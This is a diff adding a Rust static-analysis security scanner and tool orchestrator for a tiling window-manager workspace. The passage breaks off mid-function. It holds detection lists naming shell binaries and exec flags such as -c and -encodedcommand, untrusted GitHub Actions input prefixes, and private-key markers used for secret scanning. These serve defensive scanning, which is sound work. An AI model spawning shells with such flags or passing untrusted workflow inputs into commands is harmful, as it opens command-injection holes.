@@ -1,0 +1,1967 @@
+//! Built-in zero-dependency SAST scanner and external SAST tool orchestrator (`cargo xtask security`).
+
+use std::collections::BTreeSet;
+use std::env;
+use std::fs::{self, File};
+use std::io::Read;
+use std::path::{Path, PathBuf};
+use std::process::Command;
+
+use crate::{Token, TokenKind, collect_rs_files, count_brackets_outside_strings, tokenize_rust};
+
+const MAX_SECRET_SCAN_BYTES: u64 = 2 * 1024 * 1024;
+const BINARY_SNIFF_BYTES: usize = 8 * 1024;
+
+const REQUIRED_SEMGREP_RULE_IDS: &[&str] = &[
+    "aerospace.rust.command-shell-injection",
+    "aerospace.rust.banned-windows-apis",
+    "aerospace.rust.banned-macos-apis",
+    "aerospace.rust.unsafe-transmute",
+    "aerospace.rust.tmpdir-daemon-state",
+    "aerospace.rust.tokio-mpsc-subscriber",
+    "aerospace.js.bridge-eval-and-banned-gnome-apis",
+    "aerospace.json.gnome-unlock-dialog",
+    "aerospace.actions.untrusted-expression-in-run",
+];
+
+const BANNED_RUST_IDENTIFIERS: &[(&str, &str)] = &[
+    (
+        "BeginDeferWindowPos",
+        "banned Windows API (cross-process tiling stall; AGENTS.md §4)",
+    ),
+    (
+        "CreateProcessWithTokenW",
+        "banned Windows API (fails ERROR_PRIVILEGE_NOT_HELD under uiAccess; use PROC_THREAD_ATTRIBUTE_PARENT_PROCESS; AGENTS.md §4)",
+    ),
+    (
+        "CreateProcessAsUserW",
+        "banned Windows API (fails ERROR_PRIVILEGE_NOT_HELD under uiAccess; AGENTS.md §4)",
+    ),
+    (
+        "SetWindowCompositionAttribute",
+        "banned Windows API (fails E_ACCESSDENIED cross-process; use IApplicationView::SetCloak; TDD.md §9.4)",
+    ),
+    (
+        "HWND_MESSAGE",
+        "banned Windows API (drops broadcast messages; use hidden WS_OVERLAPPEDWINDOW; AGENTS.md §4)",
+    ),
+    (
+        "SWP_NOSENDCHANGING",
+        "banned Windows flag (breaks app min-size invariants; AGENTS.md §4)",
+    ),
+    (
+        "ScreenCaptureKit",
+        "banned macOS framework (triggers Sequoia Screen Recording nag; AGENTS.md §4)",
+    ),
+    (
+        "kCGWindowName",
+        "banned macOS CGWindowList key (triggers Sequoia Screen Recording nag; AGENTS.md §4)",
+    ),
+    (
+        "kCGWindowOwnerName",
+        "banned macOS CGWindowList key (triggers Sequoia Screen Recording nag; AGENTS.md §4)",
+    ),
+    (
+        "AXManualAccessibility",
+        "banned macOS AX attribute (hurts Electron/Chromium perf; AGENTS.md §4)",
+    ),
+    (
+        "pressedMouseButtons",
+        "banned macOS API off-main (use CGEventSourceButtonState; AGENTS.md §4)",
+    ),
+    (
+        "_CS_DARWIN_USER_TEMP_DIR",
+        "banned macOS temp path (72h dirhelper purge; use ~/.local/state/aerospace-rs or _CS_DARWIN_USER_CACHE_DIR; AGENTS.md §4)",
+    ),
+];
+
+const BANNED_RUST_STRING_LITERALS: &[(&str, &str)] = &[
+    (
+        "AXManualAccessibility",
+        "banned macOS private AX attribute string (hurts Electron/Chromium perf; AGENTS.md §4)",
+    ),
+    (
+        "ScreenCaptureKit",
+        "banned macOS ScreenCaptureKit framework reference (triggers Sequoia Screen Recording nag; AGENTS.md §4)",
+    ),
+    (
+        "HIToolbox",
+        "banned direct HIToolbox framework link (link Carbon instead; AGENTS.md §4)",
+    ),
+    (
+        "_CS_DARWIN_USER_TEMP_DIR",
+        "banned macOS temp path constant (72h dirhelper purge; AGENTS.md §4)",
+    ),
+];
+
+const SHELL_BASENAMES: &[&str] = &[
+    "sh",
+    "bash",
+    "zsh",
+    "dash",
+    "ash",
+    "ksh",
+    "cmd",
+    "cmd.exe",
+    "powershell",
+    "powershell.exe",
+    "pwsh",
+    "pwsh.exe",
+];
+
+const SHELL_EXEC_FLAGS: &[&str] = &["-c", "/c", "-command", "-encodedcommand"];
+
+const UNTRUSTED_GHA_PREFIXES: &[&str] = &[
+    "github.head_ref",
+    "github.event.issue.",
+    "github.event.pull_request.",
+    "github.event.comment.",
+    "github.event.review.",
+    "github.event.review_comment.",
+    "github.event.discussion.",
+    "github.event.head_commit.",
+    "github.event.commits",
+    "github.event.pages",
+    "github.event.workflow_run.",
+    "github.event.inputs.",
+    "inputs.",
+];
+
+const PEM_BEGIN_MARKER: &str = concat!("-----", "BEGIN ");
+const PEM_END_MARKER: &str = concat!("PRIVATE ", "KEY-----");
+const PEM_END_BLOCK_MARKER: &str = concat!("PRIVATE ", "KEY BLOCK-----");
+
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub struct SastFinding {
+    pub rule_id: &'static str,
+    pub path: PathBuf,
+    pub line: usize,
+    pub message: String,
+}
+
+impl SastFinding {
+    pub fn format_line(&self) -> String {
+        format!(
+            "[{}] {}:{}: {}",
+            self.rule_id,
+            self.path.display(),
+            self.line,
+            self.message
+        )
+    }
+}
+
+pub fn run_builtin_sast(workspace_root: &Path) -> Result<(), String> {
+    let mut findings = Vec::new();
+    findings.extend(verify_semgrep_ruleset_present(workspace_root));
+    findings.extend(scan_workspace_rust_security(workspace_root));
+    findings.extend(scan_workspace_bridges(workspace_root));
+    findings.extend(scan_workspace_workflows(workspace_root));
+    findings.extend(scan_workspace_secrets(workspace_root));
+
+    if findings.is_empty() {
+        println!(
+            "sast (built-in): OK (checked Rust hard-bans, FFI unwind boundaries, bridges, GitHub workflows, secrets, and .semgrep/ ruleset)"
+        );
+        Ok(())
+    } else {
+        let mut msg = String::from("SAST security findings detected:\n");
+        for finding in findings {
+            msg.push_str("  - ");
+            msg.push_str(&finding.format_line());
+            msg.push('\n');
+        }
+        Err(msg)
+    }
+}
+
+pub fn run_security_suite(workspace_root: &Path, strict_tools: bool) -> Result<(), String> {
+    run_builtin_sast(workspace_root)?;
+
+    let cargo = env::var("CARGO").unwrap_or_else(|_| "cargo".to_owned());
+    let mut failures = Vec::new();
+
+    // 1. Supply-chain advisory/license/ban SAST (`cargo-deny`)
+    run_optional_tool(
+        "cargo-deny",
+        &cargo,
+        &["deny", "--locked", "check"],
+        workspace_root,
+        strict_tools,
+        &mut failures,
+    );
+
+    // 2. RustSec advisory audit (`cargo-audit`)
+    run_optional_tool(
+        "cargo-audit",
+        &cargo,
+        &["audit"],
+        workspace_root,
+        strict_tools,
+        &mut failures,
+    );
+
+    // 3. Semantic SAST (`opengrep` preferred, falls back to `semgrep`), aligned with CI `--strict`
+    let ruleset = workspace_root
+        .join(".semgrep")
+        .join("aerospace-security.yml");
+    let ruleset_str = ruleset.to_string_lossy().into_owned();
+    if command_exists("opengrep") {
+        run_external_checked(
+            "opengrep",
+            "opengrep",
+            &["scan", "--config", &ruleset_str, "--strict", "--error", "."],
+            workspace_root,
+            &mut failures,
+        );
+    } else if command_exists("semgrep") {
+        run_external_checked(
+            "semgrep",
+            "semgrep",
+            &["scan", "--config", &ruleset_str, "--strict", "--error", "."],
+            workspace_root,
+            &mut failures,
+        );
+    } else if strict_tools {
+        failures.push(
+            "required tool `opengrep` (or `semgrep`) not found in PATH (--strict-tools)".to_owned(),
+        );
+    } else {
+        println!(
+            "sast (opengrep/semgrep): SKIPPED (not installed locally; enforced in CI security.yml)"
+        );
+    }
+
+    // 4. Secret scanner (`gitleaks`) with `.gitleaks.toml` excluding `target/` & `node_modules/`
+    let gitleaks_cfg = workspace_root.join(".gitleaks.toml");
+    let gitleaks_cfg_str = gitleaks_cfg.to_string_lossy().into_owned();
+    run_optional_tool(
+        "gitleaks",
+        "gitleaks",
+        &[
+            "dir",
+            "--no-banner",
+            "--redact",
+            "--config",
+            &gitleaks_cfg_str,
+            ".",
+        ],
+        workspace_root,
+        strict_tools,
+        &mut failures,
+    );
+
+    // 5. GitHub Actions SAST (`zizmor`), aligned with CI `--persona pedantic`
+    run_optional_tool(
+        "zizmor",
+        "zizmor",
+        &["--persona", "pedantic", ".github/workflows"],
+        workspace_root,
+        strict_tools,
+        &mut failures,
+    );
+
+    if failures.is_empty() {
+        Ok(())
+    } else {
+        let mut msg = String::from("security scan failed:\n");
+        for fail in failures {
+            msg.push_str("  - ");
+            msg.push_str(&fail);
+            msg.push('\n');
+        }
+        Err(msg)
+    }
+}
+
+fn run_optional_tool(
+    binary_probe: &str,
+    program: &str,
+    args: &[&str],
+    cwd: &Path,
+    strict_tools: bool,
+    failures: &mut Vec<String>,
+) {
+    if command_exists(binary_probe) {
+        run_external_checked(binary_probe, program, args, cwd, failures);
+    } else if strict_tools {
+        failures.push(format!(
+            "required tool `{binary_probe}` not found in PATH (--strict-tools)"
+        ));
+    } else {
+        println!("sast ({binary_probe}): SKIPPED (not installed locally; enforced in CI)");
+    }
+}
+
+fn run_external_checked(
+    label: &str,
+    program: &str,
+    args: &[&str],
+    cwd: &Path,
+    failures: &mut Vec<String>,
+) {
+    eprintln!("==> {program} {}", args.join(" "));
+    match Command::new(program).args(args).current_dir(cwd).status() {
+        Ok(status) if status.success() => {
+            println!("sast ({label}): OK");
+        }
+        Ok(status) => {
+            failures.push(format!(
+                "`{program} {}` failed with {status}",
+                args.join(" ")
+            ));
+        }
+        Err(err) => {
+            failures.push(format!("failed to execute `{program}`: {err}"));
+        }
+    }
+}
+
+fn command_exists(name: &str) -> bool {
+    let Some(path_var) = env::var_os("PATH") else {
+        return false;
+    };
+    for dir in env::split_paths(&path_var) {
+        if is_executable_in_dir(&dir, name) {
+            return true;
+        }
+    }
+    false
+}
+
+#[cfg(unix)]
+fn is_executable_in_dir(dir: &Path, name: &str) -> bool {
+    use std::os::unix::fs::PermissionsExt;
+
+    let candidate = dir.join(name);
+    fs::metadata(&candidate)
+        .is_ok_and(|meta| meta.is_file() && (meta.permissions().mode() & 0o111 != 0))
+}
+
+#[cfg(windows)]
+fn is_executable_in_dir(dir: &Path, name: &str) -> bool {
+    let pathext = env::var("PATHEXT").unwrap_or_else(|_| ".EXE;.CMD;.BAT;.COM".to_owned());
+    for ext in pathext.split(';').filter(|e| !e.is_empty()) {
+        let candidate = dir.join(format!("{name}{ext}"));
+        if fs::metadata(&candidate).is_ok_and(|meta| meta.is_file()) {
+            return true;
+        }
+    }
+    false
+}
+
+#[cfg(not(any(unix, windows)))]
+fn is_executable_in_dir(dir: &Path, name: &str) -> bool {
+    dir.join(name).is_file()
+}
+
+pub fn verify_semgrep_ruleset_content(path: &Path, content: &str) -> Vec<SastFinding> {
+    let active_ids: BTreeSet<&str> = content
+        .lines()
+        .filter_map(|line| {
+            let trimmed = line.trim();
+            if trimmed.starts_with('#') {
+                return None;
+            }
+            let after_id = trimmed
+                .strip_prefix("- id:")
+                .or_else(|| trimmed.strip_prefix("id:"))?;
+            let id = after_id
+                .split('#')
+                .next()
+                .unwrap_or("")
+                .trim()
+                .trim_matches('"')
+                .trim_matches('\'');
+            (!id.is_empty()).then_some(id)
+        })
+        .collect();
+
+    let mut findings = Vec::new();
+    for &required_id in REQUIRED_SEMGREP_RULE_IDS {
+        if !active_ids.contains(required_id) {
+            findings.push(SastFinding {
+                rule_id: "sast.ruleset-incomplete",
+                path: path.to_path_buf(),
+                line: 1,
+                message: format!("required active SAST rule `{required_id}` is missing"),
+            });
+        }
+    }
+    findings
+}
+
+fn verify_semgrep_ruleset_present(workspace_root: &Path) -> Vec<SastFinding> {
+    let ruleset = workspace_root
+        .join(".semgrep")
+        .join("aerospace-security.yml");
+    let Ok(content) = fs::read_to_string(&ruleset) else {
+        return vec![SastFinding {
+            rule_id: "sast.ruleset-missing",
+            path: ruleset,
+            line: 1,
+            message: "missing custom SAST ruleset `.semgrep/aerospace-security.yml`".to_owned(),
+        }];
+    };
+    verify_semgrep_ruleset_content(&ruleset, &content)
+}
+
+fn scan_workspace_rust_security(workspace_root: &Path) -> Vec<SastFinding> {
+    let crates_dir = workspace_root.join("crates");
+    let mut files = Vec::new();
+    collect_rs_files(&crates_dir, &mut files);
+    files.sort();
+
+    let mut findings = Vec::new();
+    for file in files {
+        let Ok(source) = fs::read_to_string(&file) else {
+            continue;
+        };
+        let rel = file
+            .strip_prefix(workspace_root)
+            .unwrap_or(&file)
+            .to_path_buf();
+        findings.extend(scan_rust_source(&rel, &source));
+    }
+    findings
+}
+
+pub fn scan_rust_source(rel_path: &Path, source: &str) -> Vec<SastFinding> {
+    let lines: Vec<&str> = source.lines().collect();
+    let tokens = tokenize_rust(source);
+    let mut findings = Vec::new();
+    let rel_str = rel_path.to_string_lossy().replace('\\', "/");
+
+    let ctx = RustScanCtx {
+        rel_path,
+        lines: &lines,
+        tokens: &tokens,
+        is_prod_file: rel_str.contains("/src/") || rel_str.ends_with("/build.rs"),
+        forbids_tmpdir: rel_str.starts_with("crates/aero-ipc/src/")
+            || rel_str.starts_with("crates/aero-daemon/src/")
+            || rel_str.starts_with("crates/aero-backend-macos/src/"),
+        is_ipc_src: rel_str.starts_with("crates/aero-ipc/src/"),
+        test_ranges: collect_cfg_test_token_ranges(&tokens),
+        command_aliases: collect_command_aliases(&tokens),
+    };
+
+    for (idx, tok) in tokens.iter().enumerate() {
+        check_banned_rust_token(&ctx, idx, tok, &mut findings);
+        check_rust_security_patterns(&ctx, idx, tok, &mut findings);
+    }
+
+    findings
+}
+
+struct RustScanCtx<'a> {
+    rel_path: &'a Path,
+    lines: &'a [&'a str],
+    tokens: &'a [Token],
+    is_prod_file: bool,
+    forbids_tmpdir: bool,
+    is_ipc_src: bool,
+    test_ranges: Vec<(usize, usize)>,
+    command_aliases: BTreeSet<String>,
+}
+
+impl RustScanCtx<'_> {
+    fn is_in_test_code(&self, tok_idx: usize) -> bool {
+        self.test_ranges
+            .iter()
+            .any(|&(start, end)| tok_idx >= start && tok_idx <= end)
+    }
+}
+
+fn check_banned_rust_token(
+    ctx: &RustScanCtx<'_>,
+    idx: usize,
+    tok: &Token,
+    findings: &mut Vec<SastFinding>,
+) {
+    if tok.kind == TokenKind::Ident {
+        for &(banned, reason) in BANNED_RUST_IDENTIFIERS {
+            if tok.text == banned {
+                findings.push(SastFinding {
+                    rule_id: "sast.rust.banned-api",
+                    path: ctx.rel_path.to_path_buf(),
+                    line: tok.line,
+                    message: format!("banned identifier `{banned}`: {reason}"),
+                });
+            }
+        }
+
+        if tok.text == "NSScreen"
+            && ctx.tokens.get(idx + 1).is_some_and(|t| t.text == "::")
+            && ctx.tokens.get(idx + 2).is_some_and(|t| {
+                t.kind == TokenKind::Ident && matches!(t.text.as_str(), "main" | "mainScreen")
+            })
+        {
+            findings.push(SastFinding {
+                rule_id: "sast.rust.banned-macos-nsscreen-main",
+                path: ctx.rel_path.to_path_buf(),
+                line: tok.line,
+                message:
+                    "banned macOS API `NSScreen::main` / `NSScreen::mainScreen` (AGENTS.md §4)"
+                        .to_owned(),
+            });
+        }
+
+        if matches!(tok.text.as_str(), "transmute" | "transmute_copy")
+            && !has_sast_allow(ctx.lines, tok.line, "transmute")
+        {
+            findings.push(SastFinding {
+                rule_id: "sast.rust.transmute",
+                path: ctx.rel_path.to_path_buf(),
+                line: tok.line,
+                message: "avoid `transmute`/`transmute_copy` (prefer safe conversions, or justify with `// SAST-ALLOW(transmute): <reason>`)".to_owned(),
+            });
+        }
+    } else if tok.kind == TokenKind::StringLit && ctx.is_prod_file && !ctx.is_in_test_code(idx) {
+        for &(needle, reason) in BANNED_RUST_STRING_LITERALS {
+            if tok.text == needle || tok.text.contains(&format!("framework={needle}")) {
+                findings.push(SastFinding {
+                    rule_id: "sast.rust.banned-macos-literal",
+                    path: ctx.rel_path.to_path_buf(),
+                    line: tok.line,
+                    message: format!("banned macOS string literal `{needle}`: {reason}"),
+                });
+            }
+        }
+    }
+}
+
+fn check_rust_security_patterns(
+    ctx: &RustScanCtx<'_>,
+    idx: usize,
+    tok: &Token,
+    findings: &mut Vec<SastFinding>,
+) {
+    let in_prod_code = ctx.is_prod_file && !ctx.is_in_test_code(idx);
+
+    if ctx.forbids_tmpdir
+        && in_prod_code
+        && ((tok.kind == TokenKind::Ident && tok.text == "temp_dir")
+            || (tok.kind == TokenKind::StringLit && tok.text == "TMPDIR"))
+        && !has_sast_allow(ctx.lines, tok.line, "temp-dir")
+    {
+        findings.push(SastFinding {
+            rule_id: "sast.rust.tmpdir-state",
+            path: ctx.rel_path.to_path_buf(),
+            line: tok.line,
+            message: "never place daemon/IPC/macOS sockets or WAL in `temp_dir()` / `$TMPDIR` (72h macOS dirhelper deletion; AGENTS.md §4)".to_owned(),
+        });
+    }
+
+    if ctx.is_ipc_src
+        && in_prod_code
+        && tok.kind == TokenKind::Ident
+        && tok.text == "mpsc"
+        && !has_sast_allow(ctx.lines, tok.line, "tokio-mpsc")
+    {
+        findings.push(SastFinding {
+            rule_id: "sast.rust.tokio-mpsc-subscriber",
+            path: ctx.rel_path.to_path_buf(),
+            line: tok.line,
+            message: "do not use `mpsc` in `aero-ipc` for drop-oldest subscriber queues (use RingBuf + Notify; AGENTS.md §4)".to_owned(),
+        });
+    }
+
+    if in_prod_code
+        && tok.kind == TokenKind::Ident
+        && ctx.command_aliases.contains(&tok.text)
+        && ctx.tokens.get(idx + 1).is_some_and(|t| t.text == "::")
+        && ctx
+            .tokens
+            .get(idx + 2)
+            .is_some_and(|t| t.kind == TokenKind::Ident && t.text == "new")
+        && ctx.tokens.get(idx + 3).is_some_and(|t| t.text == "(")
+        && is_suspicious_shell_command(ctx.tokens, idx + 4)
+        && !has_sast_allow(ctx.lines, tok.line, "shell-exec")
+    {
+        findings.push(SastFinding {
+            rule_id: "sast.rust.shell-spawn",
+            path: ctx.rel_path.to_path_buf(),
+            line: tok.line,
+            message: "spawning OS shell via `Command::new(...)` requires audited `// SAST-ALLOW(shell-exec): <reason>` and env-var parameter passing (AGENTS.md §4)".to_owned(),
+        });
+    }
+
+    check_extern_fn_catch_unwind(ctx, idx, tok, findings);
+}
+
+fn check_extern_fn_catch_unwind(
+    ctx: &RustScanCtx<'_>,
+    idx: usize,
+    tok: &Token,
+    findings: &mut Vec<SastFinding>,
+) {
+    if !ctx.is_prod_file || tok.kind != TokenKind::Ident || tok.text != "extern" {
+        return;
+    }
+    let fn_idx = match ctx.tokens.get(idx + 1) {
+        Some(next) if next.kind == TokenKind::Ident && next.text == "fn" => idx + 1,
+        Some(next)
+            if next.kind == TokenKind::StringLit
+                && ctx
+                    .tokens
+                    .get(idx + 2)
+                    .is_some_and(|t| t.kind == TokenKind::Ident && t.text == "fn") =>
+        {
+            idx + 2
+        }
+        _ => return,
+    };
+
+    // Distinguish definitions (`extern "C" fn name(...) { ... }`) from fn-pointer types (`extern "C" fn(...)`).
+    if !ctx
+        .tokens
+        .get(fn_idx + 1)
+        .is_some_and(|t| t.kind == TokenKind::Ident)
+    {
+        return;
+    }
+
+    if has_sast_allow(ctx.lines, tok.line, "ffi-unwind") {
+        return;
+    }
+
+    if let Some(body_tokens) = find_fn_body_tokens(ctx.tokens, fn_idx + 2) {
+        if !body_invokes_catch_unwind(body_tokens) {
+            findings.push(SastFinding {
+                rule_id: "sast.rust.ffi-missing-catch-unwind",
+                path: ctx.rel_path.to_path_buf(),
+                line: tok.line,
+                message: "`extern` callback must guard its body with a `catch_unwind(...)` call (AGENTS.md §5.1)".to_owned(),
+            });
+        }
+    }
+}
+
+fn collect_command_aliases(tokens: &[Token]) -> BTreeSet<String> {
+    let mut aliases = BTreeSet::new();
+    aliases.insert("Command".to_owned());
+    let mut idx = 0usize;
+    while idx + 2 < tokens.len() {
+        if tokens[idx].kind == TokenKind::Ident
+            && tokens[idx].text == "Command"
+            && tokens[idx + 1].kind == TokenKind::Ident
+            && tokens[idx + 1].text == "as"
+            && tokens[idx + 2].kind == TokenKind::Ident
+        {
+            aliases.insert(tokens[idx + 2].text.clone());
+        }
+        idx += 1;
+    }
+    aliases
+}
+
+fn is_suspicious_shell_command(tokens: &[Token], arg_start_idx: usize) -> bool {
+    let Some(close_paren) = find_matching_delim(tokens, arg_start_idx, "(", ")") else {
+        return false;
+    };
+    let arg_tokens = &tokens[arg_start_idx..close_paren];
+    if arg_tokens.is_empty() {
+        return false;
+    }
+
+    // Check literal shell binary as first argument: `Command::new("sh")` / `Command::new("/bin/bash")`.
+    if let Some(first_str) = arg_tokens.iter().find(|t| t.kind == TokenKind::StringLit) {
+        if is_shell_binary_literal(&first_str.text) {
+            return true;
+        }
+        // Known non-shell literal (e.g., `Command::new("git").arg("sh")`) -> safe.
+        if arg_tokens.len() == 1 {
+            return false;
+        }
+    }
+
+    // Non-literal binary (e.g., `Command::new(shell)`): flag if the same statement chains `.arg("-c")` / `.args(["-c", ...])`.
+    let mut cursor = close_paren + 1;
+    while cursor < tokens.len() && tokens[cursor].text != ";" && tokens[cursor].text != "}" {
+        if tokens[cursor].text == "."
+            && tokens.get(cursor + 1).is_some_and(|t| {
+                t.kind == TokenKind::Ident && matches!(t.text.as_str(), "arg" | "args")
+            })
+            && tokens.get(cursor + 2).is_some_and(|t| t.text == "(")
+        {
+            if let Some(arg_end) = find_matching_delim(tokens, cursor + 3, "(", ")") {
+                for tok in &tokens[cursor + 3..arg_end] {
+                    if tok.kind == TokenKind::StringLit {
+                        let lower = tok.text.to_ascii_lowercase();
+                        if SHELL_EXEC_FLAGS.contains(&lower.as_str()) {
+                            return true;
+                        }
+                    }
+                }
+                cursor = arg_end + 1;
+                continue;
+            }
+        }
+        cursor += 1;
+    }
+
+    false
+}
+
+fn is_shell_binary_literal(raw: &str) -> bool {
+    let basename = raw
+        .rsplit(['/', '\\'])
+        .next()
+        .unwrap_or(raw)
+        .to_ascii_lowercase();
+    SHELL_BASENAMES.contains(&basename.as_str())
+}
+
+fn find_matching_delim(
+    tokens: &[Token],
+    after_open_idx: usize,
+    open: &str,
+    close: &str,
+) -> Option<usize> {
+    let mut depth = 1usize;
+    let mut cursor = after_open_idx;
+    while cursor < tokens.len() {
+        if tokens[cursor].kind == TokenKind::Punct {
+            if tokens[cursor].text == open {
+                depth += 1;
+            } else if tokens[cursor].text == close {
+                depth -= 1;
+                if depth == 0 {
+                    return Some(cursor);
+                }
+            }
+        }
+        cursor += 1;
+    }
+    None
+}
+
+fn collect_cfg_test_token_ranges(tokens: &[Token]) -> Vec<(usize, usize)> {
+    let mut ranges = Vec::new();
+    let mut idx = 0usize;
+    while idx + 6 < tokens.len() {
+        if tokens[idx].text == "#"
+            && tokens[idx + 1].text == "["
+            && tokens[idx + 2].kind == TokenKind::Ident
+            && tokens[idx + 2].text == "cfg"
+            && tokens[idx + 3].text == "("
+            && tokens[idx + 4].kind == TokenKind::Ident
+            && tokens[idx + 4].text == "test"
+            && tokens[idx + 5].text == ")"
+            && tokens[idx + 6].text == "]"
+        {
+            let mut cursor = idx + 7;
+            // Skip stacked outer attributes `#[...]`
+            while cursor + 1 < tokens.len()
+                && tokens[cursor].text == "#"
+                && tokens[cursor + 1].text == "["
+            {
+                if let Some(attr_end) = find_matching_delim(tokens, cursor + 2, "[", "]") {
+                    cursor = attr_end + 1;
+                } else {
+                    break;
+                }
+            }
+            // Scan forward to item's `{` without crossing a top-level `;` (external `mod tests;`!).
+            let mut paren = 0usize;
+            let mut bracket = 0usize;
+            while cursor < tokens.len() {
+                if tokens[cursor].kind == TokenKind::Punct {
+                    match tokens[cursor].text.as_str() {
+                        "(" => paren += 1,
+                        ")" => paren = paren.saturating_sub(1),
+                        "[" => bracket += 1,
+                        "]" => bracket = bracket.saturating_sub(1),
+                        ";" if paren == 0 && bracket == 0 => break,
+                        "{" if paren == 0 && bracket == 0 => {
+                            if let Some(close_brace) =
+                                find_matching_delim(tokens, cursor + 1, "{", "}")
+                            {
+                                ranges.push((cursor, close_brace));
+                                idx = close_brace;
+                            }
+                            break;
+                        }
+                        _ => {}
+                    }
+                }
+                cursor += 1;
+            }
+        }
+        idx += 1;
+    }
+    ranges
+}
+
+fn find_fn_body_tokens(tokens: &[Token], start_idx: usize) -> Option<&[Token]> {
+    let mut idx = start_idx;
+    let mut paren = 0usize;
+    let mut bracket = 0usize;
+    let mut angle = 0usize;
+    let mut saw_param_list_close = false;
+
+    while idx < tokens.len() {
+        if tokens[idx].kind == TokenKind::Punct {
+            match tokens[idx].text.as_str() {
+                "(" => paren += 1,
+                ")" => {
+                    paren = paren.saturating_sub(1);
+                    if paren == 0 && bracket == 0 && angle == 0 {
+                        saw_param_list_close = true;
+                    }
+                }
+                "[" => bracket += 1,
+                "]" => bracket = bracket.saturating_sub(1),
+                "<" if paren == 0 && bracket == 0 => angle += 1,
+                ">" if paren == 0 && bracket == 0 => angle = angle.saturating_sub(1),
+                ";" if paren == 0 && bracket == 0 && angle == 0 => return None,
+                "{" => {
+                    let close = find_matching_delim(tokens, idx + 1, "{", "}")?;
+                    if saw_param_list_close && paren == 0 && bracket == 0 && angle == 0 {
+                        return Some(&tokens[idx + 1..close]);
+                    }
+                    // Skip const-generic `{ ... }` expression inside signature
+                    idx = close + 1;
+                    continue;
+                }
+                _ => {}
+            }
+        }
+        idx += 1;
+    }
+    None
+}
+
+fn body_invokes_catch_unwind(body_tokens: &[Token]) -> bool {
+    for (idx, tok) in body_tokens.iter().enumerate() {
+        if tok.kind != TokenKind::Ident || tok.text != "catch_unwind" {
+            continue;
+        }
+        let Some(next) = body_tokens.get(idx + 1) else {
+            continue;
+        };
+        if next.kind == TokenKind::Punct && next.text == "(" {
+            return true;
+        }
+        // Turbofish call: `catch_unwind::<_, _>(...)`
+        if next.kind == TokenKind::Punct
+            && next.text == "::"
+            && body_tokens.get(idx + 2).is_some_and(|t| t.text == "<")
+        {
+            if let Some(gt_idx) = find_matching_delim(body_tokens, idx + 3, "<", ">") {
+                if body_tokens.get(gt_idx + 1).is_some_and(|t| t.text == "(") {
+                    return true;
+                }
+            }
+        }
+    }
+    false
+}
+
+fn has_sast_allow(lines: &[&str], one_based_line: usize, rule_tag: &str) -> bool {
+    if one_based_line == 0 || one_based_line > lines.len() {
+        return false;
+    }
+    let marker = format!("SAST-ALLOW({rule_tag}):");
+    let mut cursor = one_based_line - 1;
+    let mut in_multiline_attr = false;
+    let mut attr_bracket_balance: i32 = 0;
+
+    while cursor > 0 {
+        cursor -= 1;
+        let trimmed = lines[cursor].trim();
+
+        if in_multiline_attr {
+            attr_bracket_balance += count_brackets_outside_strings(trimmed);
+            if trimmed.starts_with("#[") && attr_bracket_balance >= 0 {
+                in_multiline_attr = false;
+                attr_bracket_balance = 0;
+            }
+            continue;
+        }
+
+        // Skip doc comments `///` (cannot hold `SAST-ALLOW` directives), check normal `//` comments.
+        if trimmed.starts_with("///") {
+            continue;
+        }
+        if let Some(comment) = trimmed.strip_prefix("//") {
+            if let Some((_, reason)) = comment.split_once(&marker) {
+                if !reason.trim().is_empty() {
+                    return true;
+                }
+            }
+            continue;
+        }
+        if trimmed.starts_with("#[") {
+            continue;
+        }
+        if trimmed.ends_with(']') {
+            let balance = count_brackets_outside_strings(trimmed);
+            if balance < 0 {
+                in_multiline_attr = true;
+                attr_bracket_balance = balance;
+                continue;
+            }
+        }
+        break;
+    }
+    false
+}
+
+fn scan_workspace_bridges(workspace_root: &Path) -> Vec<SastFinding> {
+    let bridges_dir = workspace_root.join("bridges");
+    if !bridges_dir.is_dir() {
+        return Vec::new();
+    }
+    let mut files = Vec::new();
+    collect_files_by_ext(&bridges_dir, &["js", "mjs", "qml", "json"], &mut files);
+    files.sort();
+
+    let mut findings = Vec::new();
+    for file in files {
+        let Ok(content) = fs::read_to_string(&file) else {
+            continue;
+        };
+        let rel = file
+            .strip_prefix(workspace_root)
+            .unwrap_or(&file)
+            .to_path_buf();
+        findings.extend(scan_bridge_source(&rel, &content));
+    }
+    findings
+}
+
+fn has_ext(path: &Path, expected: &str) -> bool {
+    path.extension()
+        .and_then(|e| e.to_str())
+        .is_some_and(|ext| ext.eq_ignore_ascii_case(expected))
+}
+
+pub fn scan_bridge_source(rel_path: &Path, content: &str) -> Vec<SastFinding> {
+    let rel_str = rel_path.to_string_lossy().replace('\\', "/");
+    let mut findings = Vec::new();
+
+    if rel_str.ends_with("bridges/gnome-shell/metadata.json") {
+        findings.extend(scan_gnome_metadata_json(rel_path, content));
+        return findings;
+    }
+
+    let is_js = has_ext(rel_path, "js") || has_ext(rel_path, "mjs");
+    let is_qml = has_ext(rel_path, "qml");
+    if !is_js && !is_qml {
+        return findings;
+    }
+
+    let tokens = tokenize_js_like(content);
+    let is_gnome = rel_str.contains("bridges/gnome-shell/") && is_js;
+    let is_kwin = rel_str.contains("bridges/kwin-plasma6/") && is_qml;
+
+    for (idx, tok) in tokens.iter().enumerate() {
+        check_js_token_rules(
+            rel_path,
+            &tokens,
+            idx,
+            tok,
+            is_gnome,
+            is_kwin,
+            &mut findings,
+        );
+    }
+
+    findings
+}
+
+fn scan_gnome_metadata_json(rel_path: &Path, content: &str) -> Vec<SastFinding> {
+    let mut findings = Vec::new();
+    match serde_json::from_str::<serde_json::Value>(content) {
+        Ok(val) => {
+            if let Some(modes) = val
+                .get("session-modes")
+                .and_then(serde_json::Value::as_array)
+            {
+                for mode in modes {
+                    if mode.as_str() == Some("unlock-dialog") {
+                        findings.push(SastFinding {
+                            rule_id: "sast.bridge.gnome-unlock-dialog",
+                            path: rel_path.to_path_buf(),
+                            line: 1,
+                            message: "never declare `unlock-dialog` session-mode in GNOME metadata.json (EGO rejection; AGENTS.md §4)".to_owned(),
+                        });
+                    }
+                }
+            }
+        }
+        Err(_) => {
+            if content.contains("unlock-dialog") {
+                findings.push(SastFinding {
+                    rule_id: "sast.bridge.gnome-unlock-dialog",
+                    path: rel_path.to_path_buf(),
+                    line: 1,
+                    message: "never declare `unlock-dialog` session-mode in GNOME metadata.json (EGO rejection; AGENTS.md §4)".to_owned(),
+                });
+            }
+        }
+    }
+    findings
+}
+
+fn check_js_token_rules(
+    rel_path: &Path,
+    tokens: &[Token],
+    idx: usize,
+    tok: &Token,
+    is_gnome: bool,
+    is_kwin: bool,
